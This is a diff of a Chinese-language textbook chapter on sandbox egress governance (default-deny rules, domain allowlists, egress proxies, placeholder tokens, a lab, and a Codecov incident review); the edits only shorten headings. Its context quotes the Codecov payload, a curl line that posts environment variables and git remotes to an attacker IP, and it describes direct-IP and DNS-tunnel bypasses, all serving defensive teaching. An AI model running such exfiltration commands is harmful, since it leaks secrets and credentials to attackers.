@@ -6,7 +6,7 @@
 > - 能够为沙箱搭建"默认拒绝 + 域名白名单 + 出口代理"的出站治理栈，并识破直连 IP、DNS 隧道等绕过手法；
 > - 会用占位符令牌（Placeholder Token）架构把真实密钥从沙箱可达范围内彻底移除。
 
-## 15.0 开篇：一条出站连接，一笔全量泄漏
+## 15.0 开篇：一条出站连接
 
 2021 年 4 月，代码覆盖率服务商 Codecov 发现自家 Bash Uploader 脚本被篡改（事件详见 15.6 节复盘）。攻击者插入的载荷只有一行：
 
@@ -20,7 +20,7 @@ curl -sm 0.5 -d "$(git remote -v)<<<<<< ENV $(env)" https://攻击者IP/upload/v
 
 本章的根本矛盾由此展开：**隔离机制限制的是"沙箱能触达什么资源"，而出站网络是一个不鉴权、不审计、带宽充足的全局资源出口**。只要这个口子开着，前面章节里所有精心收窄的攻击面（文件系统、系统调用、设备）读到的东西——源码、密钥、私有数据——都会在几分钟内飞出去。我们要做三件事：把数据面收拢（15.2），把策略面立起来（15.3），把凭证从沙箱可达范围内物理移除（15.4）。
 
-## 15.1 出站即边界：数据外泄的三条通道
+## 15.1 出站即边界：三条外泄通道
 
 先把威胁模型钉死。沙箱内的攻击者（被漏洞利用的代码、被间接提示词注入劫持的 Agent 工具调用，见第 2 章）手里有两个能力的**组合**：任意文件/内存读取 + 任意出站网络。单独任何一个都不致命，组合起来就是完整的数据外泄（Data Exfiltration）原语。外泄通道也不止 HTTP 一条：
 
@@ -40,7 +40,7 @@ curl -sm 0.5 -d "$(git remote -v)<<<<<< ENV $(env)" https://攻击者IP/upload/v
 
 一句话总结本节：**默认拒绝是前提，白名单是能力，凭证不落地是兜底**。下面按数据面、策略面、凭证面逐层展开。
 
-## 15.2 沙箱网络数据面：从 veth 到 eBPF
+## 15.2 网络数据面：veth 到 eBPF
 
 ### 15.2.1 内核虚拟设备基石
 
@@ -91,7 +91,7 @@ int tun_open(const char *name, short flags /* IFF_TUN 或 IFF_TAP */) {
 
 **CNI（Container Network Interface）不是实现，是规范**：运行时把 `CNI_COMMAND=ADD`、`CNI_CONTAINERID`、`CNI_NETNS=/proc/<pid>/ns/net` 等环境变量交给一个插件二进制，插件负责建 veth/配 IP（IPAM 可以是内置、host-local 或 DHCP），返回结果 JSON。Kubernetes 的 NetworkPolicy 声明本身不产生任何数据面，真正落地的是所选 CNI 插件（Cilium/Calico……）的策略引擎。这个"声明与执行分离"的模型正好是 15.3 节策略面的部署形态。
 
-### 15.2.2 无特权网络：slirp4netns、pasta、gvproxy
+### 15.2.2 slirp4netns/pasta/gvproxy
 
 veth、bridge、TAP 全都要求 `CAP_NET_ADMIN`。Rootless 容器理论上可以在**自己拥有的用户命名空间（User Namespace）+ 网络命名空间**里获得这个能力（见第 3 章），但许多发行版默认收紧非特权 user namespace，且 userns 内网桥的邻居发现、端口转发都要重做。于是出现了"把整栈搬到用户态"的三代方案：
 
@@ -106,7 +106,7 @@ veth、bridge、TAP 全都要求 `CAP_NET_ADMIN`。Rootless 容器理论上可�
 | pasta | 无（纯用户态） | 头翻译 → 宿主机 socket | 接近内核 | Rootless Podman 5.0+ 默认 |
 | gvproxy | 宿主机进程级 | gVisor netstack 虚拟路由 | 中 | Podman Machine |
 
-### 15.2.3 eBPF/XDP 拦截：策略执行点该放在哪
+### 15.2.3 eBPF/XDP：策略执行点
 
 先给铁律：**策略执行点必须在沙箱网络命名空间之外**。沙箱内的 iptables/nftables 需要 `NET_ADMIN` 才改得动，而一旦代码逃逸或拿到该能力，墙内之墙形同虚设——这与第 18 章"监控探针不能放在沙箱内部"是同一个论证。可用的挂载点从早到晚排成一列：
 
@@ -130,7 +130,7 @@ veth、bridge、TAP 全都要求 `CAP_NET_ADMIN`。Rootless 容器理论上可�
 - **TC eBPF**：在 veth 两端挂 `clsact` qdisc，入/出方向都能执行 BPF 程序（`tc filter add dev veth0 egress bpf da obj policy.o sec to_network`），可读连接跟踪、可改包头、可 `bpf_redirect` 直接转发。Cilium 的数据面正是 tc：`bpf_lxc.o` 挂在每个 Pod 的 veth 上，把标签（label）编译成数字身份，用 BPF map 做 O(1) 的策略查找与有状态放行——相比 iptables 随规则数线性扫描，万级规则也不退化。这就是"沙箱出站白名单"在 Kubernetes 里的正统形态（NetworkPolicy 的 L3/L4 由 tc eBPF 执行）。
 - **L7**：eBPF 不解析 HTTP，Cilium 的做法是用 sockmap/sk_msg 把匹配 L7 策略的 socket 重定向到每节点的 Envoy，由 Envoy 执行 HTTP/gRPC/Kafka 层的允许/拒绝/替换。**这一层与 15.3/15.4 节的出口代理是同一件事的两种部署形态**：Cilium 的 Envoy 与本章 Lab 里的 mitmproxy 扮演相同的"困惑的代理人（Confused Deputy）防线"角色——它认识真密钥，沙箱不认识。
 
-## 15.3 出口治理：默认拒绝、域名白名单与 TLS 中间人
+## 15.3 出口治理：白名单与 TLS 中间人
 
 ### 15.3.1 默认拒绝出站
 
@@ -189,7 +189,7 @@ table inet sbx_egress {
 
 注意 `REJECT` 与 `DROP` 的区别是有意为之：对 IMDS 返回明确的拒绝（让良性探测快速失败），对内网段静默丢弃（不给扫描者回声）。
 
-### 15.3.2 域名白名单：DNS 合成 IP + 代理 SNI 校验
+### 15.3.2 域名白名单：合成 IP 与 SNI
 
 企业白名单要按**域名**表达，但内核只会按 IP 过滤，而 CDN 域名对应的 IP 天天变。工业标准架构是 DNS 与代理两处协作，缺一不可：
 
@@ -198,7 +198,7 @@ table inet sbx_egress {
 
 透明劫持（本节第 1 段代码的 REDIRECT）在这里变得不可或缺：**显式代理（`HTTPS_PROXY` 环境变量）会被攻击代码直接清掉**，只有网络层劫持让"忽略代理"等于"断网"。
 
-### 15.3.3 TLS MITM：看见、改掉、也看得破
+### 15.3.3 TLS MITM：看见、改写、识破
 
 中间人（Man-in-the-Middle, MITM）代理让沙箱信任企业/平台自签根证书，从而能明文检视 HTTPS——这是 15.4 节凭证替换的执行基础，也是内容审计的来源。两个边界必须诚实写明：
 
@@ -207,7 +207,7 @@ table inet sbx_egress {
 
 顺带一个前瞻：ECH（Encrypted Client Hello，加密客户端问候）会把 SNI 一并加密，届时"代理读 SNI"将退化，名称级 HTTPS 过滤的权威必须移回 DNS 侧（配合禁用 DoH 逃逸）或端到端能力授权。今天的主流部署仍建立在明文 SNI 上。
 
-### 15.3.4 直连 IP 与 DNS 隧道：白名单的两条地道与两堵墙
+### 15.3.4 直连 IP 与 DNS 隧道：绕过
 
 攻击者不解析域名、直接 `curl https://203.0.113.9` 怎么办？DNS 重写完全失效。对策是"段封锁 + 名字策略"的组合：15.3.1 的链已把私网/链路本地物理切断；对公网 IP 段，透明劫持会把**一切** 80/443 拖进代理，而代理发现 `Host`/SNI 是个 IP 地址——不在域名名单——直接拒绝。换句话说：**DNS 白名单负责"便利地放行好的"，IP 段封锁与代理名字校验负责"确定性地拦住坏的"**，两者互为冗余。
 
@@ -266,7 +266,7 @@ run_sandbox(task_script, env={
 
 同样的哲学在其他隔离栈里早已存在：WASI 的 socket 能力必须由宿主机显式导入沙箱实例（见第 13 章），Firecracker 用 vsock 承担控制面从而数据面可以全拒（见第 9 章）。网络出站治理不是新增特例，而是"环境权限 → 能力"范式转移补上的最后一块拼图。
 
-## 15.5 Lab：无密钥沙箱 + 可信出口代理原型
+## 15.5 Lab：无密钥沙箱+可信出口代理
 
 **环境要求**：Linux 宿主机（Ubuntu 24.04，内核含 `nf_tables`；Docker Engine 24+ 与 Compose v2）。全程不需要宿主机 root 之外的网络改造，两道闸门分别装在两个容器里：**默认拒绝**在沙箱自己的网络命名空间（`NET_ADMIN` 只给入口脚本用；沙箱内规则若随该能力一起暴露给不可信代码则不可依赖，生产部署应把同一条链移到宿主机网桥，由 `DOCKER-USER` 版本接管，见 15.3.1），**透明劫持**在代理容器的命名空间里——原因见下面 `proxy/gw.nft` 那段，一句话：策略执行点必须在沙箱之外。
 
@@ -541,9 +541,9 @@ denied: host not in allowlist [403]
 
 逐条对照本章论点：步骤 1–2 证明**恶意脚本即使 `env` 全量外发成功也只拿到占位符**，而合法任务照常工作；步骤 3 展示令牌作用域；步骤 4 展示直连 IP 与"可达但被策略拒"；步骤 5 展示 DNS 隧道被白名单解析器消除；步骤 7 里代理日志同时是策略执行点和凭证使用审计——正是 15.4 承诺"审计白送"的具象。
 
-## 15.6 事故复盘：凭证是怎么从"隔离良好"的环境里飞走的
+## 15.6 事故复盘：凭证如何外泄
 
-### Codecov Bash Uploader 供应链事件（2021-04）
+### Codecov Bash Uploader 供应链事件
 
 **时间线**：攻击者先从 Codecov 公开发布的 Docker 镜像中提取了云存储凭据——官方事后报告确认，入侵起点是镜像构建流程的失误，凭据被烘焙进了镜像；未经授权的篡改自 2021-01-31 起持续到 04-01，被替换为带恶意载荷版本的是官方统称"Bash Uploaders"的一整套上传器——Linux 下的 Bash Uploader 脚本，以及 Codecov GitHub Action、CircleCI Orb、Bitrise Step，并不限于某一类运行环境；载荷即 15.0 节那行把 `$(env)` POST 到硬编码攻击者 IP 的 curl；04-01 Codecov 察觉，04-14 公开披露——Codecov 自身拥有 2.9 万余企业客户，首版通报按当时使用 Bash Uploader 的客户比例（约 4%）圈定受影响面，后续修正进一步收窄了范围；客户侧的善后以轮换全部暴露于 CI 的云凭证收场。
 
